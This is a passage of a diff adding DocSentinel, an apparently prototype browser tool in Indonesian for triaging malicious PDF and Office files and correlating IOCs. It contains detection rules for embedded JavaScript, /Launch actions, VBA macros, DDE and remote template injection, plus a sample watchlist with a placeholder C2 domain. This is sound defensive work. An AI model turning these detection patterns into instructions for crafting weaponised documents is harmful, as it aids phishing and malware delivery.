@@ -1,0 +1,744 @@
+<title>DocSentinel</title>
+<meta name="claude:viewport-fit-sides" content="cover">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link href="https://fonts.googleapis.com/css2?family=IBM+Plex+Mono:wght@400;500&family=IBM+Plex+Sans:wght@400;500;600&display=swap" rel="stylesheet">
+<style>
+/* Konsep: konsol analis dokumen. Satu kolom lebar, ringkasan di atas, detail di tab. */
+:root{
+  --bg:#F3F5F8; --surface:#FFFFFF; --surface2:#EDF1F5; --ink:#101B26; --muted:#556575; --line:#D9E0E7;
+  --accent:#1B5FD1; --accent-ink:#FFFFFF; --accent-soft:#E4EEFC;
+  --ok:#17794F; --ok-soft:#E3F4EB; --warn:#8F6200; --warn-soft:#FBF0D6;
+  --bad:#B84A12; --bad-soft:#FCE9DD; --crit:#B4233C; --crit-soft:#FBE3E8; --info:#4B6A88; --info-soft:#E8EEF4;
+  --sans:"IBM Plex Sans",system-ui,-apple-system,"Segoe UI",sans-serif; --mono:"IBM Plex Mono",ui-monospace,Menlo,Consolas,monospace;
+}
+@media (prefers-color-scheme: dark){:root:not([data-theme="light"]){
+  --bg:#0C1218; --surface:#131B23; --surface2:#1A242E; --ink:#E7EDF2; --muted:#93A3B3; --line:#263340;
+  --accent:#6EA2FF; --accent-ink:#08121F; --accent-soft:#16294A;
+  --ok:#4CC38A; --ok-soft:#10301F; --warn:#E3B341; --warn-soft:#332809;
+  --bad:#FF8A4C; --bad-soft:#3A1E0F; --crit:#FF6B81; --crit-soft:#3C121B; --info:#8FB0D0; --info-soft:#1B2A39; color-scheme:dark}}
+:root[data-theme="dark"]{
+  --bg:#0C1218; --surface:#131B23; --surface2:#1A242E; --ink:#E7EDF2; --muted:#93A3B3; --line:#263340;
+  --accent:#6EA2FF; --accent-ink:#08121F; --accent-soft:#16294A;
+  --ok:#4CC38A; --ok-soft:#10301F; --warn:#E3B341; --warn-soft:#332809;
+  --bad:#FF8A4C; --bad-soft:#3A1E0F; --crit:#FF6B81; --crit-soft:#3C121B; --info:#8FB0D0; --info-soft:#1B2A39; color-scheme:dark}
+*{box-sizing:border-box}
+body{margin:0;background:var(--bg);color:var(--ink);font:15px/1.55 var(--sans);padding-inline:max(16px,env(safe-area-inset-left,0px)) max(16px,env(safe-area-inset-right,0px));padding-block:0 48px;min-height:100vh}
+body::before{content:"";position:fixed;inset:0 0 auto;height:env(safe-area-inset-top,0px);background:var(--surface);z-index:20}
+.wrap{max-width:1160px;margin:0 auto}
+a{color:var(--accent)}
+h1,h2,h3{margin:0;font-weight:600;text-wrap:balance;letter-spacing:-.01em}
+.mono{font-family:var(--mono);font-size:.86em}
+.muted{color:var(--muted)}
+.hdr{background:var(--surface);border-bottom:1px solid var(--line);margin-inline:calc(-1*max(16px,env(safe-area-inset-left,0px))) calc(-1*max(16px,env(safe-area-inset-right,0px)));padding-inline:max(16px,env(safe-area-inset-left,0px)) max(16px,env(safe-area-inset-right,0px))}
+.hdr .wrap{display:flex;align-items:center;gap:20px;flex-wrap:wrap;padding-block:12px}
+.brand{display:flex;align-items:center;gap:10px;font-weight:600;font-size:17px;letter-spacing:-.01em}
+.brand svg{flex:none}
+.brand small{display:block;font-weight:400;font-size:11.5px;color:var(--muted);letter-spacing:0}
+nav{display:flex;gap:4px;flex-wrap:wrap;margin-left:auto}
+nav button{background:none;border:0;color:var(--muted);font:500 14px var(--sans);padding:8px 12px;border-radius:6px;cursor:pointer}
+nav button:hover{background:var(--surface2);color:var(--ink)}
+nav button[aria-current="page"]{background:var(--accent-soft);color:var(--accent)}
+:focus-visible{outline:2px solid var(--accent);outline-offset:2px}
+main{padding-top:24px}
+.view[hidden]{display:none}
+.lead{max-width:68ch;color:var(--muted);margin:6px 0 0}
+.card{background:var(--surface);border:1px solid var(--line);border-radius:8px;padding:18px}
+.stack{display:grid;grid-template-columns:minmax(0,1fr);gap:16px}.stack>*{min-width:0}
+.row{display:flex;gap:12px;align-items:center;flex-wrap:wrap}
+.grid2{display:grid;grid-template-columns:minmax(0,1.5fr) minmax(0,1fr);gap:16px}
+@media (max-width:860px){.grid2{grid-template-columns:minmax(0,1fr)}}
+.btn{white-space:nowrap;font:500 14px var(--sans);border:1px solid var(--line);background:var(--surface);color:var(--ink);padding:8px 12px;border-radius:6px;cursor:pointer}
+.btn:hover{background:var(--surface2)}
+.btn.primary{background:var(--accent);border-color:var(--accent);color:var(--accent-ink)}
+.btn.primary:hover{filter:brightness(1.08)}
+.btn.sm{padding:4px 9px;font-size:12.5px}
+.btn[disabled]{opacity:.5;cursor:not-allowed}
+.eyebrow{font:500 11.5px var(--sans);text-transform:uppercase;letter-spacing:.07em;color:var(--muted)}
+.drop{display:block;border:1.5px dashed var(--line);border-radius:8px;padding:26px 18px;text-align:center;background:var(--surface);cursor:pointer;transition:border-color .15s,background .15s}
+.drop:hover,.drop.over{border-color:var(--accent);background:var(--accent-soft)}
+.drop strong{display:block;font-size:16px}
+.samples{display:grid;grid-template-columns:repeat(auto-fill,minmax(210px,1fr));gap:8px;margin-top:10px}
+.sample{display:grid;gap:2px;text-align:left;padding:10px 12px;border:1px solid var(--line);border-radius:6px;background:var(--surface);cursor:pointer;font:inherit;color:inherit}
+.sample:hover{border-color:var(--accent)}
+.sample b{font-weight:500;font-size:13.5px}
+.sample span{font-size:12px;color:var(--muted)}
+.tid{font:500 11px var(--mono);color:var(--accent)}
+.pill{display:inline-flex;align-items:center;gap:5px;font:500 12px var(--sans);padding:2px 9px;border-radius:999px;background:var(--info-soft);color:var(--info);white-space:nowrap}
+.pill.low,.pill.ok{background:var(--ok-soft);color:var(--ok)}
+.pill.medium,.pill.warn{background:var(--warn-soft);color:var(--warn)}
+.pill.high{background:var(--bad-soft);color:var(--bad)}
+.pill.critical,.pill.crit{background:var(--crit-soft);color:var(--crit)}
+.pill.info{background:var(--info-soft);color:var(--info)}
+.verdict{display:grid;grid-template-columns:minmax(0,1fr) auto;gap:20px;align-items:center}
+@media (max-width:640px){.verdict{grid-template-columns:minmax(0,1fr)}}
+.fname{font:500 18px var(--mono);overflow-wrap:anywhere}
+.kv{display:flex;gap:6px 18px;flex-wrap:wrap;margin-top:8px;font-size:13px;color:var(--muted)}
+.kv b{color:var(--ink);font-weight:500}
+.gauges{display:flex;gap:18px;align-items:center}
+.gauge{display:grid;justify-items:center;gap:4px;font-size:12px;color:var(--muted)}
+.gauge svg{display:block}
+.chips{display:flex;gap:6px;flex-wrap:wrap}
+.chip{font:500 12px var(--mono);padding:3px 8px;border:1px solid var(--line);border-radius:5px;text-decoration:none;color:var(--ink);background:var(--surface)}
+.chip:hover{border-color:var(--accent);color:var(--accent)}
+.tabs{display:flex;gap:2px;border-bottom:1px solid var(--line);overflow-x:auto;margin-bottom:14px}
+.tabs button{background:none;border:0;border-bottom:2px solid transparent;font:500 14px var(--sans);color:var(--muted);padding:9px 14px;cursor:pointer;white-space:nowrap}
+.tabs button[aria-selected="true"]{color:var(--accent);border-bottom-color:var(--accent)}
+.finding{display:grid;grid-template-columns:4px minmax(0,1fr) auto;min-width:0;gap:12px;padding:12px 0;border-bottom:1px solid var(--line)}
+.finding:last-child{border-bottom:0}
+.finding .bar{border-radius:2px;background:var(--info)}
+.finding.critical .bar{background:var(--crit)}.finding.high .bar{background:var(--bad)}.finding.medium .bar{background:var(--warn)}.finding.low .bar{background:var(--ok)}
+.finding.fp{opacity:.55}
+.finding h3{font-size:14.5px;display:flex;gap:8px;align-items:center;flex-wrap:wrap}
+.finding p{margin:4px 0 0;font-size:13.5px;color:var(--muted)}
+.ev{font:12.5px var(--mono);background:var(--surface2);padding:6px 8px;border-radius:5px;margin-top:6px;overflow-wrap:anywhere;color:var(--ink)}
+.pts{font:500 13px var(--mono);color:var(--muted);text-align:right}
+.tbl{width:100%;border-collapse:collapse;font-size:13.5px}
+.tbl th{text-align:left;font:500 11.5px var(--sans);text-transform:uppercase;letter-spacing:.06em;color:var(--muted);padding:8px 10px;border-bottom:1px solid var(--line)}
+.tbl td{padding:9px 10px;border-bottom:1px solid var(--line);vertical-align:top;overflow-wrap:anywhere}
+.tblwrap{overflow-x:auto}
+.seg{display:inline-flex;border:1px solid var(--line);border-radius:6px;overflow:hidden}
+.seg button{border:0;background:var(--surface);font:500 13px var(--sans);padding:6px 12px;cursor:pointer;color:var(--muted)}
+.seg button[aria-pressed="true"]{background:var(--accent-soft);color:var(--accent)}
+pre.out{margin:10px 0 0;background:var(--surface2);border:1px solid var(--line);border-radius:6px;padding:12px;font:12.5px/1.5 var(--mono);max-height:380px;overflow:auto;white-space:pre-wrap;overflow-wrap:anywhere}
+.rej{border-color:var(--crit);background:var(--crit-soft)}
+.stats{display:grid;grid-template-columns:repeat(auto-fit,minmax(150px,1fr));gap:12px}
+.stat b{display:block;font:600 26px var(--sans);font-variant-numeric:tabular-nums}
+.pipe{display:grid;grid-template-columns:repeat(auto-fit,minmax(150px,1fr));gap:8px}
+.pstep{border:1px solid var(--line);border-radius:6px;padding:10px 12px;background:var(--surface)}
+.pstep b{display:block;font-size:13.5px}.pstep span{font-size:12px;color:var(--muted)}
+.graph{width:100%;height:auto;display:block}
+.graph text{fill:var(--ink);font:12px var(--sans)}
+.graph .edge{stroke:var(--line);stroke-width:1.5;fill:none}
+.graph .edge.hl,.graph .edge.hot{stroke:var(--accent);stroke-width:2.5}
+.graph .nd{cursor:pointer}
+.graph .nd rect{fill:var(--surface);stroke:var(--line)}
+.graph .nd.s rect{stroke:var(--accent)}
+.graph .nd.bad rect{stroke:var(--crit);fill:var(--crit-soft)}
+.toast{position:fixed;left:50%;bottom:calc(20px + env(safe-area-inset-bottom,0px));transform:translateX(-50%);background:var(--ink);color:var(--bg);padding:8px 14px;border-radius:6px;font-size:13px;z-index:30}
+textarea,input[type=text]{font:13px var(--mono);width:100%;background:var(--surface);color:var(--ink);border:1px solid var(--line);border-radius:6px;padding:8px}
+.sr{position:absolute;width:1px;height:1px;overflow:hidden;clip:rect(0 0 0 0)}
+@media (prefers-reduced-motion:reduce){*{transition:none!important}}
+</style>
+<header class="hdr"><div class="wrap">
+  <div class="brand">
+    <svg width="30" height="30" viewBox="0 0 30 30" aria-hidden="true"><path d="M8 3h10l6 6v18H8z" fill="none" stroke="var(--accent)" stroke-width="2" stroke-linejoin="round"/><path d="M18 3v6h6" fill="none" stroke="var(--accent)" stroke-width="2" stroke-linejoin="round"/><path d="M16 13l5 2v4c0 3-2.2 5-5 6-2.8-1-5-3-5-6v-4z" fill="var(--accent)"/></svg>
+    <div>DocSentinel<small>Analisis dokumen berbahaya dan intel IOC</small></div>
+  </div>
+  <nav aria-label="Navigasi utama">
+    <button data-nav="analisis">Analisis</button>
+    <button data-nav="ioc">IOC Hub</button>
+    <button data-nav="riwayat">Riwayat</button>
+    <button data-nav="tentang">Arsitektur</button>
+  </nav>
+</div></header>
+
+<main class="wrap">
+  <section class="view" id="v-analisis" hidden>
+    <div class="stack">
+      <div>
+        <h1>Analisis dokumen</h1>
+        <p class="lead">Unggah PDF atau dokumen Office. Isinya dibaca sebagai data dan tidak pernah dibuka atau dijalankan. Prototipe ini memproses berkas di browser Anda, tidak ada yang dikirim ke server.</p>
+      </div>
+      <div class="card">
+        <label class="drop" id="drop" for="file" tabindex="0">
+          <strong>Letakkan berkas di sini atau klik untuk memilih</strong>
+          <span class="muted">PDF, DOCX, XLSX, PPTX. Maksimal 20 MB.</span>
+          <input class="sr" type="file" id="file" accept=".pdf,.docx,.xlsx,.pptx,.docm,.xlsm,.jpg">
+        </label>
+        <div class="eyebrow" style="margin-top:16px">Sampel uji aman (dibuat di browser, bukan malware)</div>
+        <div class="samples" id="samples"></div>
+        <p class="muted" id="status" role="status" aria-live="polite" style="margin:10px 0 0;font-size:13px"></p>
+      </div>
+      <div id="result"></div>
+    </div>
+  </section>
+
+  <section class="view" id="v-ioc" hidden>
+    <div class="stack">
+      <div>
+        <h1>IOC Hub</h1>
+        <p class="lead">Indikator dari semua sampel dikumpulkan di sini, dicocokkan dengan watchlist, dan dikorelasikan. Dua sampel yang berbagi indikator yang sama ditandai sebagai satu kampanye.</p>
+      </div>
+      <div class="card"><div class="row" style="justify-content:space-between"><h2 style="font-size:16px">Grafik korelasi</h2><span class="muted" style="font-size:13px" id="clusterNote"></span></div><div id="graph" style="margin-top:10px"></div></div>
+      <div class="grid2">
+        <div class="card"><h2 style="font-size:16px;margin-bottom:8px">Semua IOC</h2><div class="tblwrap" id="iocTable"></div></div>
+        <div class="card"><h2 style="font-size:16px;margin-bottom:8px">Watchlist lokal</h2><div class="tblwrap" id="feedTable"></div>
+          <div class="eyebrow" style="margin-top:14px">Impor CSV (tipe,nilai,label)</div>
+          <label class="sr" for="csvIn">Isi CSV watchlist</label>
+          <textarea id="csvIn" rows="3" placeholder="domain,bad-host.example,Contoh pengirim phishing"></textarea>
+          <div class="row" style="margin-top:8px"><button class="btn primary sm" id="csvBtn">Impor</button><span class="muted" style="font-size:12.5px">Skor semua sampel dihitung ulang.</span></div>
+        </div>
+      </div>
+    </div>
+  </section>
+
+  <section class="view" id="v-riwayat" hidden>
+    <div class="stack">
+      <div class="row" style="justify-content:space-between"><div><h1>Riwayat dan audit</h1><p class="lead">Setiap unggahan tercatat, termasuk yang ditolak oleh Intake.</p></div><button class="btn" id="clearBtn">Kosongkan riwayat</button></div>
+      <div class="stats" id="stats"></div>
+      <div class="card"><div class="tblwrap" id="histTable"></div></div>
+    </div>
+  </section>
+
+  <section class="view" id="v-tentang" hidden>
+    <div class="stack">
+      <div><h1>Arsitektur</h1><p class="lead">Prototipe ini memperlihatkan alur dan tampilan. Mesin analisis penuh berjalan di backend terisolasi pada aplikasi sebenarnya.</p></div>
+      <div class="card"><div class="eyebrow" style="margin-bottom:10px">Alur satu sampel</div><div class="pipe" id="pipe"></div></div>
+      <div class="card"><h2 style="font-size:16px;margin-bottom:8px">Prototipe dan aplikasi sebenarnya</h2><div class="tblwrap" id="cmpTable"></div></div>
+    </div>
+  </section>
+</main>
+<div id="toast" class="toast" hidden></div>
+<script>
+'use strict';
+/* ===== Utilitas ===== */
+const enc=new TextEncoder(), dec=new TextDecoder();
+const $=(s,r=document)=>r.querySelector(s);
+const esc=s=>String(s==null?'':s).replace(/[&<>"']/g,c=>({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[c]));
+function concat(a){let n=0;for(const x of a)n+=x.length;const o=new Uint8Array(n);let p=0;for(const x of a){o.set(x,p);p+=x.length}return o}
+async function sha256(b){try{const h=new Uint8Array(await crypto.subtle.digest('SHA-256',b));return [...h].map(x=>x.toString(16).padStart(2,'0')).join('')}catch(e){return 'tidak tersedia'}}
+const fmtSize=n=>n<1024?n+' B':n<1048576?(n/1024).toFixed(1)+' KB':(n/1048576).toFixed(1)+' MB';
+const uid=()=>(self.crypto&&crypto.randomUUID)?crypto.randomUUID():'xxxxxxxx-xxxx-4xxx-yxxx-xxxxxxxxxxxx'.replace(/[xy]/g,c=>{const r=Math.random()*16|0;return(c==='x'?r:(r&3|8)).toString(16)});
+function defang(v,t){if(t==='url')return v.replace(/^http/i,'hxxp').replace(/\./g,'[.]');if(t==='domain'||t==='ip')return v.replace(/\./g,'[.]');if(t==='email')return v.replace('@','[at]').replace(/\./g,'[.]');return v}
+const decXml=s=>s.replace(/&lt;/g,'<').replace(/&gt;/g,'>').replace(/&quot;/g,'"').replace(/&apos;/g,"'").replace(/&amp;/g,'&');
+
+/* ===== ZIP (baca dari central directory, tulis tanpa kompresi) ===== */
+const u16=(d,o)=>d[o]|d[o+1]<<8, u32=(d,o)=>(d[o]|d[o+1]<<8|d[o+2]<<16|d[o+3]<<24)>>>0;
+function readZip(b){
+  let e=-1;for(let i=b.length-22;i>=Math.max(0,b.length-65557);i--){if(u32(b,i)===0x06054b50){e=i;break}}
+  if(e<0)throw new Error('bukan arsip ZIP yang valid');
+  const n=u16(b,e+10);let p=u32(b,e+16);const out=[];
+  for(let i=0;i<n;i++){
+    if(p+46>b.length||u32(b,p)!==0x02014b50)throw new Error('central directory rusak');
+    const nl=u16(b,p+28),el=u16(b,p+30),cl=u16(b,p+32);
+    out.push({name:dec.decode(b.subarray(p+46,p+46+nl)),method:u16(b,p+10),csize:u32(b,p+20),usize:u32(b,p+24),lo:u32(b,p+42)});
+    p+=46+nl+el+cl;
+  }
+  return out;
+}
+async function extract(b,en){
+  const p=en.lo,start=p+30+u16(b,p+26)+u16(b,p+28),data=b.subarray(start,start+en.csize);
+  if(en.method===0)return data;
+  if(en.method===8){const s=new Blob([data]).stream().pipeThrough(new DecompressionStream('deflate-raw'));return new Uint8Array(await new Response(s).arrayBuffer())}
+  throw new Error('metode kompresi tidak didukung');
+}
+const CRC=(()=>{const t=new Uint32Array(256);for(let n=0;n<256;n++){let c=n;for(let k=0;k<8;k++)c=c&1?0xEDB88320^(c>>>1):c>>>1;t[n]=c>>>0}return t})();
+function crc32(b){let c=0xFFFFFFFF;for(let i=0;i<b.length;i++)c=CRC[(c^b[i])&255]^(c>>>8);return(c^0xFFFFFFFF)>>>0}
+async function deflateRaw(d){const s=new Blob([d]).stream().pipeThrough(new CompressionStream('deflate-raw'));return new Uint8Array(await new Response(s).arrayBuffer())}
+function writeZip(files){
+  const parts=[],cds=[];let off=0;
+  for(const f of files){
+    const nb=enc.encode(f.name),sz=f.data.length,crc=f.crc!=null?f.crc:crc32(f.data),us=f.usize!=null?f.usize:sz,m=f.method||0;
+    const lh=new Uint8Array(30+nb.length),dv=new DataView(lh.buffer);
+    dv.setUint32(0,0x04034b50,true);dv.setUint16(4,20,true);dv.setUint16(8,m,true);dv.setUint16(12,0x21,true);
+    dv.setUint32(14,crc,true);dv.setUint32(18,sz,true);dv.setUint32(22,us,true);dv.setUint16(26,nb.length,true);lh.set(nb,30);
+    const cd=new Uint8Array(46+nb.length),cv=new DataView(cd.buffer);
+    cv.setUint32(0,0x02014b50,true);cv.setUint16(4,20,true);cv.setUint16(6,20,true);cv.setUint16(10,m,true);cv.setUint16(14,0x21,true);
+    cv.setUint32(16,crc,true);cv.setUint32(20,sz,true);cv.setUint32(24,us,true);cv.setUint16(28,nb.length,true);cv.setUint32(42,off,true);cd.set(nb,46);
+    parts.push(lh,f.data);cds.push(cd);off+=lh.length+sz;
+  }
+  const cdSize=cds.reduce((a,c)=>a+c.length,0),eo=new Uint8Array(22),ev=new DataView(eo.buffer);
+  ev.setUint32(0,0x06054b50,true);ev.setUint16(8,files.length,true);ev.setUint16(10,files.length,true);ev.setUint32(12,cdSize,true);ev.setUint32(16,off,true);
+  return concat([...parts,...cds,eo]);
+}
+
+/* ===== EXIF GPS (baca dan hapus) ===== */
+function exifGps(b){
+  try{
+    if(b[0]!==0xFF||b[1]!==0xD8)return null;
+    let p=2;
+    while(p+4<b.length&&b[p]===0xFF){
+      const m=b[p+1],len=(b[p+2]<<8)|b[p+3];
+      if(m===0xDA)break;
+      if(m===0xE1&&b[p+4]===0x45&&b[p+5]===0x78&&b[p+6]===0x69&&b[p+7]===0x66)return parseTiff(b,p+10);
+      p+=2+len;
+    }
+  }catch(e){}
+  return null;
+}
+function parseTiff(b,t){
+  const le=b[t]===0x49,dv=new DataView(b.buffer,b.byteOffset,b.byteLength);
+  const g16=o=>dv.getUint16(o,le),g32=o=>dv.getUint32(o,le);
+  const ifd0=t+g32(t+4),n=g16(ifd0);let gps=0;
+  for(let i=0;i<n;i++){const e=ifd0+2+i*12;if(g16(e)===0x8825)gps=t+g32(e+8)}
+  if(!gps)return null;
+  const gn=g16(gps),tg={};
+  for(let i=0;i<gn;i++){
+    const e=gps+2+i*12,tag=g16(e);
+    if(tag===1||tag===3)tg[tag]=String.fromCharCode(b[e+8]);
+    if(tag===2||tag===4){const o=t+g32(e+8),v=[];for(let k=0;k<3;k++)v.push(g32(o+k*8)/(g32(o+k*8+4)||1));tg[tag]=v}
+  }
+  if(!tg[2]||!tg[4])return{present:true};
+  const d=v=>v[0]+v[1]/60+v[2]/3600;
+  return{present:true,lat:d(tg[2])*(tg[1]==='S'?-1:1),lon:d(tg[4])*(tg[3]==='W'?-1:1)};
+}
+function stripExif(b){
+  const out=[b.subarray(0,2)];let p=2;
+  while(p+4<=b.length&&b[p]===0xFF){
+    const m=b[p+1],len=(b[p+2]<<8)|b[p+3];
+    if(m===0xDA)break;
+    if(!(m===0xE1&&b[p+4]===0x45&&b[p+5]===0x78))out.push(b.subarray(p,p+2+len));
+    p+=2+len;
+  }
+  out.push(b.subarray(p));return concat(out);
+}
+function mkJpegGps(){ // JPEG placeholder dengan EXIF GPS (contoh Semarang), bukan gambar yang bisa dirender
+  const t=new Uint8Array(128),v=new DataView(t.buffer);
+  t.set([0x49,0x49,0x2A,0,8,0,0,0]);
+  v.setUint16(8,1,true);v.setUint16(10,0x8825,true);v.setUint16(12,4,true);v.setUint32(14,1,true);v.setUint32(18,26,true);v.setUint32(22,0,true);
+  v.setUint16(26,4,true);
+  const ent=(i,tag,type,cnt,val)=>{const o=28+i*12;v.setUint16(o,tag,true);v.setUint16(o+2,type,true);v.setUint32(o+4,cnt,true);if(typeof val==='string'){t[o+8]=val.charCodeAt(0)}else v.setUint32(o+8,val,true)};
+  ent(0,1,2,2,'S');ent(1,2,5,3,80);ent(2,3,2,2,'E');ent(3,4,5,3,104);
+  const rat=(o,a)=>a.forEach((x,k)=>{v.setUint32(o+k*8,x[0],true);v.setUint32(o+k*8+4,x[1],true)});
+  rat(80,[[7,1],[3,1],[36,10]]);rat(104,[[110,1],[26,1],[15,1]]);
+  const seg=concat([new Uint8Array([0xFF,0xE1,0,136,0x45,0x78,0x69,0x66,0,0]),t]);
+  return concat([new Uint8Array([0xFF,0xD8]),seg,new Uint8Array([0xFF,0xD9])]);
+}
+/* ===== Aturan (di aplikasi sebenarnya: analyzer/rules/rules.yaml) ===== */
+const RULES={
+ 'pdf.js':{t:'JavaScript tertanam',sev:'high',pts:25,attack:['T1204.002'],rec:'Hapus JavaScript lewat sanitasi. Jangan buka di pembaca PDF yang mengaktifkan JavaScript.'},
+ 'pdf.openaction':{t:'Aksi otomatis saat dibuka (/OpenAction, /AA)',sev:'medium',pts:15,attack:['T1204.002'],rec:'Aksi otomatis memicu perilaku tanpa interaksi pengguna. Hapus aksi dari katalog dokumen.'},
+ 'pdf.launch':{t:'Peluncur program (/Launch)',sev:'critical',pts:40,attack:['T1204.002'],rec:'Dokumen dapat meminta pembaca menjalankan program. Perlakukan sebagai berbahaya.'},
+ 'pdf.embedded':{t:'File tertanam',sev:'high',pts:20,attack:['T1204.002'],rec:'Ekstrak dan analisis file tertanam secara terpisah di lingkungan terisolasi.'},
+ 'pdf.obf':{t:'Nama objek disamarkan atau filter berlapis',sev:'medium',pts:15,attack:['T1027'],rec:'Penyamaran umum dipakai untuk menghindari deteksi berbasis kata kunci.'},
+ 'pdf.encrypt':{t:'PDF terenkripsi',sev:'low',pts:10,attack:[],rec:'Isi tidak dapat dianalisis penuh. Minta kata sandi dari pengirim lewat jalur lain.'},
+ 'pdf.uri':{t:'Tautan eksternal (/URI)',sev:'info',pts:0,attack:[],rec:'Periksa domain tujuan. Tautan ditampilkan dalam bentuk defanged dan tidak dikunjungi.'},
+ 'pdf.objstm':{t:'Object stream terkompresi',sev:'info',pts:0,attack:[],rec:'Sebagian objek terkompresi. Analisis mendalam dilakukan mesin backend (pikepdf).'},
+ 'off.macro':{t:'Makro VBA terdeteksi',sev:'critical',pts:35,attack:['T1059.005','T1204.002'],rec:'Jangan aktifkan makro. Backend memakai olevba untuk memeriksa prosedur auto-exec secara statis.'},
+ 'off.template':{t:'Remote template injection',sev:'critical',pts:40,attack:['T1221'],rec:'Dokumen memuat templat dari server eksternal saat dibuka. Hapus relasi dan blokir domainnya.'},
+ 'off.dde':{t:'Field DDE',sev:'high',pts:30,attack:['T1559.002'],rec:'DDE dapat menjalankan perintah. Nonaktifkan DDE dan hapus field dari dokumen.'},
+ 'off.ole':{t:'Objek OLE atau ActiveX tertanam',sev:'high',pts:20,attack:['T1204.002'],rec:'Ekstrak objek dan analisis terpisah. Hapus objek pada salinan bersih.'},
+ 'off.extlink':{t:'Link eksternal workbook',sev:'medium',pts:10,attack:[],rec:'Workbook mengambil data dari sumber luar. Verifikasi sumber atau hapus tautan.'},
+ 'off.hidden':{t:'Sheet tersembunyi',sev:'low',pts:5,attack:[],rec:'Periksa isi sheet tersembunyi karena sering dipakai menyimpan data atau makro.'},
+ 'off.veryhidden':{t:'Sheet sangat tersembunyi',sev:'medium',pts:10,attack:['T1027'],rec:'Sheet ini tidak tampil di antarmuka Excel biasa. Periksa isinya.'},
+ 'ioc.feed':{t:'IOC cocok dengan watchlist',sev:'high',pts:30,attack:[],rec:'Indikator sudah dikenal sebagai infrastruktur berbahaya. Blokir di gateway email dan proksi.'}
+};
+const SEVRANK={critical:0,high:1,medium:2,low:3,info:4};
+const LV={low:'Rendah',medium:'Sedang',high:'Tinggi',critical:'Kritis'};
+const ATT={'T1566.001':['Spearphishing Attachment','T1566/001'],'T1204.002':['Malicious File','T1204/002'],'T1221':['Template Injection','T1221'],'T1137':['Office Application Startup','T1137'],'T1059.005':['Visual Basic','T1059/005'],'T1027':['Obfuscated Files or Information','T1027'],'T1559.002':['Dynamic Data Exchange','T1559/002']};
+const level=r=>r>=75?'critical':r>=50?'high':r>=25?'medium':'low';
+const plevel=r=>r>=60?'high':r>=30?'medium':'low';
+
+/* ===== Watchlist lokal (di aplikasi sebenarnya: tabel di database, impor CSV/STIX) ===== */
+let FEED=[
+ {type:'domain',value:'evil-lab.example',label:'Infrastruktur C2 lab (contoh)',source:'seed'},
+ {type:'ip',value:'203.0.113.66',label:'Rentang dokumentasi TEST-NET-3 (contoh)',source:'seed'},
+ {type:'email',value:'billing@evil-lab.example',label:'Pengirim phishing lab (contoh)',source:'seed'}
+];
+const BENIGN=['schemas.openxmlformats.org','schemas.microsoft.com','purl.org','www.w3.org','www.openxmlformats.org','ns.adobe.com','www.microsoft.com'];
+function hostOf(i){return i.type==='url'?(i.value.split('/')[2]||'').toLowerCase().replace(/:\d+$/,''):i.type==='domain'?i.value:i.type==='email'?i.value.split('@')[1]:''}
+function matchFeed(i){
+  for(const f of FEED){
+    if(f.type===i.type&&f.value===i.value)return f;
+    if(f.type==='domain'&&['url','domain','email'].includes(i.type)){const h=hostOf(i);if(h===f.value||h.endsWith('.'+f.value))return f}
+  }
+  return null;
+}
+
+/* ===== Penyusun temuan dan IOC ===== */
+function add(item,rule,ev){
+  let f=item.findings.find(x=>x.rule===rule);
+  if(!f){f={rule,evidence:'',fp:false};item.findings.push(f)}
+  if(ev)f.evidence+=(f.evidence?'\n':'')+ev;
+}
+function addIoc(item,type,value){
+  value=type==='sha256'?value:value.toLowerCase();
+  if(!item.iocs.some(i=>i.type===type&&i.value===value))item.iocs.push({type,value});
+}
+function extractIocs(item,text){
+  for(let u of text.match(/\bhttps?:\/\/[^\s"'<>\\\])}]+/gi)||[]){
+    u=u.replace(/[.,;:)]+$/,'');
+    const h=(u.split('/')[2]||'').toLowerCase().replace(/:\d+$/,'');
+    if(!h||BENIGN.includes(h))continue;
+    addIoc(item,'url',u);
+    if(/^\d{1,3}(\.\d{1,3}){3}$/.test(h))addIoc(item,'ip',h);else addIoc(item,'domain',h);
+  }
+  for(const e of text.match(/[A-Za-z0-9._%+-]+@[A-Za-z0-9-]+(?:\.[A-Za-z0-9-]+)*\.[A-Za-z]{2,}/g)||[])addIoc(item,'email',e);
+  for(const ip of text.match(/\b(?:\d{1,3}\.){3}\d{1,3}\b/g)||[])if(ip.split('.').every(n=>+n<=255)&&ip.split('.')[0]!=='0')addIoc(item,'ip',ip);
+}
+
+/* ===== Triage (Intake) ===== */
+function sniff(b){
+  let s='';for(let i=0;i<Math.min(1024,b.length);i++)s+=String.fromCharCode(b[i]);
+  if(s.includes('%PDF-'))return'pdf';
+  if(b[0]===0x50&&b[1]===0x4B&&b[2]===3&&b[3]===4)return'zip';
+  if(b[0]===0xD0&&b[1]===0xCF&&b[2]===0x11&&b[3]===0xE0)return'ole';
+  if(b[0]===0x4D&&b[1]===0x5A)return'exe';
+  if(b[0]===0xFF&&b[1]===0xD8)return'jpg';
+  return'unknown';
+}
+const EXPECT={pdf:'pdf',docx:'zip',xlsx:'zip',pptx:'zip',docm:'zip',xlsm:'zip',doc:'ole',xls:'ole',jpg:'jpg',jpeg:'jpg'};
+const KIND={pdf:'PDF',zip:'Office Open XML',ole:'Office OLE (lama)',jpg:'Gambar JPEG'};
+const MAXSIZE=20*1048576,MAXENTRIES=2000,MAXTOTAL=200*1048576,MAXRATIO=100;
+
+/* ===== Analisis PDF ===== */
+function scanPdf(item,b){
+  const t=dec.decode(b).replace(/\0/g,' ');
+  const hit=(re,rule,fmt)=>{const m=t.match(re);if(m){add(item,rule,fmt?fmt(m):'')}return !!m};
+  hit(/\/(?:JS|JavaScript)\b[^\n]{0,0}/,'pdf.js',()=>{const m=t.match(/\/JS\s*\((.{0,90})/);return m?'/JS ('+m[1].slice(0,80)+'…':'/JavaScript'});
+  if(/\/OpenAction\b/.test(t))add(item,'pdf.openaction','/OpenAction');
+  if(/\/AA\b/.test(t))add(item,'pdf.openaction','/AA (additional actions)');
+  if(/\/Launch\b/.test(t))add(item,'pdf.launch','/Launch');
+  if(/\/EmbeddedFile\b/.test(t))add(item,'pdf.embedded','/EmbeddedFile');
+  if(/\/Encrypt\b/.test(t))add(item,'pdf.encrypt','/Encrypt');
+  if(/\/ObjStm\b/.test(t))add(item,'pdf.objstm','/ObjStm');
+  const hex=t.match(/\/[A-Za-z]*#[0-9A-Fa-f]{2}[A-Za-z0-9#]*/g);
